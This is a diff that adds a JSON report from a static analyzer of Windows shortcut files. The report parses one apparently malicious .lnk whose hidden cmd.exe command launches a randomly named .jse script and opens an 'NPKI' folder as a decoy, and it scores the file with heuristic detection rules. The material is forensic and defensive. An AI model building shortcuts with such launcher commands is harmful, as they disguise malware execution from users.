@@ -1,0 +1,480 @@
+{
+  "schema_version": "2.0",
+  "engine_version": "2.0.0",
+  "analysis_mode": "static_only",
+  "summary": {
+    "requested": 1,
+    "analyzed": 1,
+    "operational_errors": 0,
+    "recognized_lnk": 1,
+    "yara": {
+      "status": "not_requested",
+      "backend": null,
+      "errors": []
+    },
+    "yara_x": {
+      "status": "not_requested",
+      "backend": null,
+      "errors": []
+    }
+  },
+  "results": [
+    {
+      "schema_version": "2.0",
+      "engine_version": "2.0.0",
+      "source": {
+        "id": "07d0e55029e1d3eb4697a659f83fa0351423b8e2233348d708acd6c3696761e7",
+        "path_id": "9720a39d889928caabf4975cc1af561d686b6e0e7b6c3c4e270edd6e6c408332",
+        "name": "0543b29f3813cd37ee7b94eebf55fef9",
+        "size": 912,
+        "sha256": "07d0e55029e1d3eb4697a659f83fa0351423b8e2233348d708acd6c3696761e7"
+      },
+      "recovery_gaps": [],
+      "header": {
+        "header_size": 76,
+        "link_clsid": "0114020000000000c000000000000046",
+        "link_flags_raw": 227,
+        "link_flags": [
+          "HasLinkTargetIDList",
+          "HasLinkInfo",
+          "HasArguments",
+          "HasIconLocation",
+          "IsUnicode"
+        ],
+        "file_attributes_raw": 32,
+        "file_attributes": [
+          "ARCHIVE"
+        ],
+        "creation_time": "2010-11-20T21:29:12.100330Z",
+        "creation_time_raw": 129347621521003300,
+        "access_time": "2010-11-20T21:29:12.100330Z",
+        "access_time_raw": 129347621521003300,
+        "write_time": "2010-11-20T21:29:12.115930Z",
+        "write_time_raw": 129347621521159300,
+        "target_file_size": 302592,
+        "icon_index": 3,
+        "show_command": 7,
+        "hot_key": 0,
+        "reserved": [
+          0,
+          0,
+          0
+        ]
+      },
+      "link_target_id_list": {
+        "offset": 76,
+        "declared_size": 297,
+        "effective_size": 297,
+        "terminated": true,
+        "items": [
+          {
+            "offset": 78,
+            "size": 20,
+            "class_type": 31,
+            "class_name": "RootFolderShellItem",
+            "status": "preserved",
+            "strings": [],
+            "raw_sha256": "6f1308c46a3be253c3553833c6bf570322fc2f5e1d830f2732f028558707460b",
+            "raw_preview_hex": "14001f50e04fd020ea3a6910a2d808002b30309d",
+            "guid": "20d04fe0-3aea-1069-a2d8-08002b30309d",
+            "guid_name": "This PC"
+          },
+          {
+            "offset": 98,
+            "size": 25,
+            "class_type": 47,
+            "class_name": "VolumeShellItem",
+            "status": "preserved",
+            "strings": [
+              "/C:\\"
+            ],
+            "raw_sha256": "4d17e7f3b6680b6b14fbbc530b7767fdc74c41ab7d09c2427ffe97bbe574aaa1",
+            "raw_preview_hex": "19002f433a5c00000000000000000000000000000000000000"
+          },
+          {
+            "offset": 123,
+            "size": 82,
+            "class_type": 49,
+            "class_name": "FileEntryShellItem",
+            "status": "preserved",
+            "strings": [
+              "Windows",
+              "Windows"
+            ],
+            "raw_sha256": "e2fa36582ae19dd18297ac214248a49745319536e63021b576ef2b3f27ed8c27",
+            "raw_preview_hex": "5200310000000000334bf52d100057696e646f7773003c0008000400efbeee3aa314334bf52d2a00000005020000000001000000000000000000000000000000570069006e0064006f007700730000001600"
+          },
+          {
+            "offset": 205,
+            "size": 86,
+            "class_type": 49,
+            "class_name": "FileEntryShellItem",
+            "status": "preserved",
+            "strings": [
+              "System32",
+              "System32"
+            ],
+            "raw_sha256": "23f0ccb6749db33bb64ad4bba52f8aa8cad39a8afb008c6b0f10e174f80a31db",
+            "raw_preview_hex": "5600310000000000784baf02100053797374656d333200003e0008000400efbeee3aa414784baf022a000000bc070000000001000000000000000000000000000000530079007300740065006d003300320000001800"
+          },
+          {
+            "offset": 291,
+            "size": 82,
+            "class_type": 50,
+            "class_name": "FileEntryShellItem",
+            "status": "preserved",
+            "strings": [
+              "cmd.exe",
+              "cmd.exe"
+            ],
+            "raw_sha256": "91f94668afd62f9a69763f9d499c21ee92fcfd09c09efad49b4d8b66bdac3df1",
+            "raw_preview_hex": "52003200009e0400743da7ab2000636d642e657865003c0008000400efbe743da7ab743da7ab2a000000354b000000000100000000000000000000000000000063006d0064002e0065007800650000001600"
+          }
+        ]
+      },
+      "link_info": {
+        "offset": 375,
+        "declared_size": 74,
+        "effective_size": 74,
+        "header_size": 28,
+        "flags_raw": 1,
+        "flags": [
+          "VolumeIDAndLocalBasePath"
+        ],
+        "offsets": {
+          "volume_id": 28,
+          "local_base_path": 45,
+          "common_network_relative_link": 0,
+          "common_path_suffix": 73
+        },
+        "local_base_path": {
+          "text": "C:\\Windows\\System32\\cmd.exe",
+          "encoding": "ascii",
+          "confidence": 1.0,
+          "ambiguous": false,
+          "candidates": [
+            {
+              "encoding": "ascii",
+              "score": 1.0
+            }
+          ],
+          "had_errors": false,
+          "offset": 420,
+          "byte_length": 27,
+          "contains_non_ascii_bytes": false,
+          "raw_hex": "433a5c57696e646f77735c53797374656d33325c636d642e657865"
+        },
+        "common_path_suffix": {
+          "text": "",
+          "encoding": "ascii",
+          "confidence": 1.0,
+          "ambiguous": false,
+          "candidates": [
+            {
+              "encoding": "ascii",
+              "score": 1.0
+            }
+          ],
+          "had_errors": false,
+          "offset": 448,
+          "byte_length": 0,
+          "contains_non_ascii_bytes": false,
+          "raw_hex": ""
+        },
+        "volume": {
+          "size": 17,
+          "drive_type": 3,
+          "serial_number": "502a7761",
+          "label": {
+            "text": "",
+            "encoding": "ascii",
+            "confidence": 1.0,
+            "ambiguous": false,
+            "candidates": [
+              {
+                "encoding": "ascii",
+                "score": 1.0
+              }
+            ],
+            "had_errors": false,
+            "offset": 419,
+            "byte_length": 0,
+            "contains_non_ascii_bytes": false,
+            "raw_hex": ""
+          }
+        }
+      },
+      "string_data": {
+        "command_line_arguments": {
+          "text": "/c start rzaxbudoju.jse&start explorer NPKI&exit",
+          "encoding": "utf-16-le",
+          "confidence": 1.0,
+          "ambiguous": false,
+          "candidates": [
+            {
+              "encoding": "utf-16-le",
+              "score": 1.0
+            }
+          ],
+          "had_errors": false,
+          "offset": 449,
+          "declared_characters": 48,
+          "contains_non_ascii_bytes": false,
+          "raw_hex": "2f006300200073007400610072007400200072007a00610078006200750064006f006a0075002e006a007300650026007300740061007200740020006500780070006c006f0072006500720020004e0050004b00490026006500780069007400"
+        },
+        "icon_location": {
+          "text": "%SystemRoot%\\System32\\shell32.dll",
+          "encoding": "utf-16-le",
+          "confidence": 1.0,
+          "ambiguous": false,
+          "candidates": [
+            {
+              "encoding": "utf-16-le",
+              "score": 1.0
+            }
+          ],
+          "had_errors": false,
+          "offset": 547,
+          "declared_characters": 33,
+          "contains_non_ascii_bytes": false,
+          "raw_hex": "2500530079007300740065006d0052006f006f00740025005c00530079007300740065006d00330032005c007300680065006c006c00330032002e0064006c006c00"
+        }
+      },
+      "extra_data": [
+        {
+          "offset": 615,
+          "size": 16,
+          "signature": "0xA0000005",
+          "type": "SpecialFolderDataBlock",
+          "strings": [],
+          "raw_preview_hex": "10000000050000a025000000d5000000",
+          "special_folder_id": 37,
+          "id_list_offset": 213
+        },
+        {
+          "offset": 631,
+          "size": 28,
+          "signature": "0xA000000B",
+          "type": "KnownFolderDataBlock",
+          "strings": [],
+          "raw_preview_hex": "1c0000000b0000a0774ec11ae7025d4eb7442eb1ae5198b7d5000000",
+          "known_folder_guid_hex": "774ec11ae7025d4eb7442eb1ae5198b7",
+          "id_list_offset": 213
+        },
+        {
+          "offset": 659,
+          "size": 153,
+          "signature": "0xA0000009",
+          "type": "PropertyStoreDataBlock",
+          "strings": [
+            "1SPS",
+            "S-1-5-21-3127808682-3200335638-4162967579-1000"
+          ],
+          "raw_preview_hex": "99000000090000a08d00000031535053e28a5846bc4c3843bbfc139326986dce7100000004000000001f0000002f00000053002d0031002d0035002d00320031002d0033003100320037003800300038003600380032002d0033003200300030",
+          "property_store": {
+            "payload_size": 145,
+            "payload_sha256": "0ec7520fa38e77b7d78969e696438692e8956a07c4ed60b00244a4c9b91dcf76",
+            "storage_signature_offsets": [
+              4
+            ]
+          }
+        },
+        {
+          "offset": 812,
+          "size": 96,
+          "signature": "0xA0000003",
+          "type": "TrackerDataBlock",
+          "strings": [
+            "user-pc"
+          ],
+          "raw_preview_hex": "60000000030000a05800000000000000757365722d70630000000000000000000c2fcd2d9ee0d14da2a384b6fbd85fb62360cd54baa1e71198c7002269fe282d0c2fcd2d9ee0d14da2a384b6fbd85fb62360cd54baa1e71198c7002269fe282d",
+          "machine_id": "user-pc",
+          "droid_volume_hex": "0c2fcd2d9ee0d14da2a384b6fbd85fb6",
+          "droid_file_hex": "2360cd54baa1e71198c7002269fe282d",
+          "birth_droid_volume_hex": "0c2fcd2d9ee0d14da2a384b6fbd85fb6",
+          "birth_droid_file_hex": "2360cd54baa1e71198c7002269fe282d"
+        }
+      ],
+      "overlay": null,
+      "fallback_strings": [
+        "/C:\\",
+        "Windows",
+        "System32",
+        "cmd.exe",
+        "aw*P",
+        "C:\\Windows\\System32\\cmd.exe",
+        "1SPS",
+        "user-pc",
+        "Windows",
+        "System32",
+        "cmd.exe",
+        "0/c start rzaxbudoju.jse&start explorer NPKI&exit!%SystemRoot%\\System32\\shell32.dll",
+        "S-1-5-21-3127808682-3200335638-4162967579-1000"
+      ],
+      "parse": {
+        "recognized_lnk": true,
+        "complete": true,
+        "partial": false,
+        "recovered": false,
+        "sections": [
+          "ShellLinkHeader",
+          "LinkTargetIDList",
+          "LinkInfo",
+          "StringData",
+          "ExtraData"
+        ],
+        "bytes_consumed": 912
+      },
+      "anomalies": [],
+      "canonical": {
+        "target_path": "C:\\Windows\\System32\\cmd.exe",
+        "arguments_raw": "/c start rzaxbudoju.jse&start explorer NPKI&exit",
+        "combined_command": "C:\\Windows\\System32\\cmd.exe /c start rzaxbudoju.jse&start explorer NPKI&exit",
+        "behavior_command": "C:\\Windows\\System32\\cmd.exe /c start rzaxbudoju.jse&start explorer NPKI&exit",
+        "icon_location": "%SystemRoot%\\System32\\shell32.dll",
+        "relative_path": "",
+        "working_dir": "",
+        "urls": [],
+        "unc_paths": [],
+        "executables": [
+          "cmd.exe",
+          "rzaxbudoju.jse"
+        ],
+        "direct_urls": [],
+        "direct_unc_paths": [],
+        "direct_executables": [
+          "cmd.exe",
+          "rzaxbudoju.jse"
+        ],
+        "decoded_base64": [],
+        "obfuscation": [],
+        "command_entropy": 4.787,
+        "source_fields": {
+          "string_data.command_line_arguments": "/c start rzaxbudoju.jse&start explorer NPKI&exit",
+          "string_data.icon_location": "%SystemRoot%\\System32\\shell32.dll",
+          "link_info.local_base_path": "C:\\Windows\\System32\\cmd.exe",
+          "id_list.items[1]": "/C:\\",
+          "id_list.items[2]": "Windows Windows",
+          "id_list.items[3]": "System32 System32",
+          "id_list.items[4]": "cmd.exe cmd.exe",
+          "extra_data[2]": "1SPS S-1-5-21-3127808682-3200335638-4162967579-1000",
+          "extra_data[3]": "user-pc"
+        }
+      },
+      "detection": {
+        "schema_version": "1.0",
+        "score": 20,
+        "verdict": "undetermined",
+        "indicators": [
+          {
+            "rule_id": "DET_LOLBIN_INVOCATION",
+            "score": 8,
+            "description": "Shortcut invokes a commonly abused native binary",
+            "evidence": {
+              "programs": [
+                "cmd.exe"
+              ],
+              "source_fields": [
+                "canonical.combined_command"
+              ]
+            }
+          },
+          {
+            "rule_id": "DET_MULTI_STAGE_COMMAND_CHAIN",
+            "score": 12,
+            "description": "Interpreter command contains multiple chained operations",
+            "evidence": {
+              "operator_count": 2,
+              "source_field": "canonical.combined_command"
+            }
+          }
+        ],
+        "calibration": "heuristic score; not a malware probability",
+        "limitations": [
+          "static_only",
+          "no_associated_payload_verdict",
+          "requires_benign_false_positive_evaluation"
+        ]
+      },
+      "attack_chain": {
+        "schema_version": "1.0",
+        "primary_role": "linker",
+        "secondary_roles": [
+          "launcher"
+        ],
+        "confidence": "high",
+        "stages": [
+          {
+            "index": 0,
+            "role": "launcher",
+            "program": "cmd.exe",
+            "source_fields": [
+              "target_path"
+            ]
+          },
+          {
+            "index": 1,
+            "role": "launcher",
+            "program": "rzaxbudoju.jse",
+            "source_fields": [
+              "canonical.combined_command"
+            ],
+            "offset": 37
+          }
+        ],
+        "evidence": [
+          {
+            "rule_id": "AC_LINK_INDIRECT_HANDOFF",
+            "source_field": "canonical.combined_command",
+            "source_fields": [
+              "canonical.combined_command"
+            ],
+            "observed": "rzaxbudoju.jse",
+            "explanation": "A proxy/interpreter hands control to a companion or remote resource",
+            "attack_candidates": [
+              "T1218"
+            ]
+          }
+        ],
+        "intrinsic_assessment": {
+          "label": "undetermined",
+          "score": 20,
+          "reasons": [
+            "DET_LOLBIN_INVOCATION",
+            "DET_MULTI_STAGE_COMMAND_CHAIN"
+          ]
+        },
+        "dependency_context": {
+          "references": [
+            "rzaxbudoju.jse"
+          ],
+          "associated_payload_verdict": null,
+          "affects_intrinsic_assessment": false
+        },
+        "limitations": [
+          "static_only",
+          "targets_and_resources_not_accessed"
+        ]
+      },
+      "analysis_mode": "static_only",
+      "yara": {
+        "requested": false,
+        "static_only": true,
+        "status": "not_requested",
+        "backend": null,
+        "matches": [],
+        "errors": []
+      },
+      "yara_x": {
+        "requested": false,
+        "static_only": true,
+        "status": "not_requested",
+        "backend": null,
+        "matches": [],
+        "errors": []
+      }
+    }
+  ],
+  "errors": [],
+  "outputs": {}
+}
